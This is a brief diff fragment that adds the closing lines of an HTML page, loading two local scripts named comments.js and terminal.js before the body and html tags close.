+    <script src="../../../js/comments.js"></script>
+    <script src="../../../js/terminal.js"></script>
+</body>
+</html> 
